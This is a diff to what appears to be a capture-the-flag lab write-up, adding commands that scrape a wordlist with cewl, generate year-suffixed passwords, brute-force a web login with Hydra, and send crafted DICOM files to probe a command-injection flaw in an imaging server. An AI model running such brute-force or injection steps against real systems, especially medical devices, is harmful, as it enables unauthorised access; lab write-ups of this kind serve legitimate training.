@@ -33,22 +33,68 @@ I looked at DevTools and tried just a and a as user and password for various log
 ```
 sudo cewl -d 2 -m 3 -o --lowercase http://target_IP/&/Path/RidgeRunner_84 -w base_words.txt
 ```
-followed by a quick python script to Caps & append using the clues given such as ! and two to four digits for a year, to the list of words at base_words.txt
+
+followed by a quick python script to Caps & append using the clues given such as the two to four digits for a year, to the list of words at base_words.txt
+```
+python3 -c '
+words = [w.strip() for w in open("base_words.txt") if w.strip()]
+years = [str(y) for y in range(1960, 2027)]
+out = set()
+for w in words:
+    for base in (w, w.capitalize()):
+        for y in years:
+            out.add(f"{base}{y}")
+open("passwords.txt", "w").write("\n".join(sorted(out)) + "\n")
+print(f"Generated {len(out)} passwords")
+'
+```
 
 That then allows us to give Hydra a go
 ```
-hydra -l base_users.txt -P passwords.txt 10.128.176.2 -s 8080 http-post-form "/peakbook/:login=^USER^&password=^PASS^:Incorrect email/username or password."
+hydra -l RidgeRunner_84 -P passwords.txt <target ip> -s 8080 http-post-form "/peakbook/:login=^USER^&password=^PASS^:Incorrect email/username or password."
 ```
 
-It took a little while, but I probably got a little too excited with years for a CTF room.. anyways
+It took a little while, but I probably got a little too excited with the number of words for a CTF room.. anyways
 we got access to PeakBook which revealed RidgeRunner_84's real name was based on a film about a footballer Ben Dit, yes becks!
 Somewhat unsurprisingly Ben has a friend connection with our good friend the Dr... sadly it was to extort him, and Doc Will provides a photograph of an image scanner screen.
 That image provides the first answer for the room What is the AE title ? _______
 Looking up Called AE title, brings in the other port from the earlier scan no.11112
 So the call and calling titles are used for the medical device to communicate with the DICOM server, narrowing it down there is a known explolit with the Remote Code Execution (RCE) via command injection as shown here https://github.com/trickest/cve/blob/main/2026/CVE-2026-5663.md
 
-I looked at how I could take advantage of the Calling / Called titles from the image and found an DICOM uses `echoscu` for verification with a fairly smple command
-echoscu <ip> 11112 -aet <calling title> -aec <called title>
+
+
+I looked at how I could take advantage of the Calling / Called titles from the image and found an DICOM uses `echoscu` for verification with a fairly simple command
+```
+echoscu <target ip> 11112 -aet <calling title> -aec <called title>
+```
+nb you need to target the generated ip from thm and not the ip & port provided in the screengrab as would likely be the case in the real world
 
 As we've now accessed the server, the aim for me here is to see what commands we can use as inputs to reveal the structure of the database.
 Some payloads are required before finding that the InstitutionName field uses an unquoted shell command.
+
+```
+# looking for the vulnerable field
+for cmd in dump2dcm dcmodify dcmdump storescu; do
+  command -v "$cmd" && echo "OK: $cmd" || echo "MISSING: $cmd"
+done
+
+# create minimal DICOM file with a placeholder name and institution
+mkdir -p ~/sq3_thm && cd ~/sq3_thm
+cat <<'EOF' > sample.dump
+(0008,0016) UI =CTImageStorage
+(0008,0018) UI 1.2.826.0.1.3680043.2.1125.1.123456.1
+(0008,0060) CS [CT]
+(0008,0080) LO [TestClinic]
+(0010,0010) PN [Test^Patient]
+(0010,0020) LO [PAT001]
+EOF
+
+dump2dcm sample.dump sample.dcm
+
+# display the full dataset
+dcmdump sample.dcm
+
+# modify for cyphercreek
+dcmodify -m "(0008,0080)=CypherCreekCheck" sample.dcm
+storescu -v -aet <calling title> -aec <called title> <target ip> 11112 sample.dcm
+```
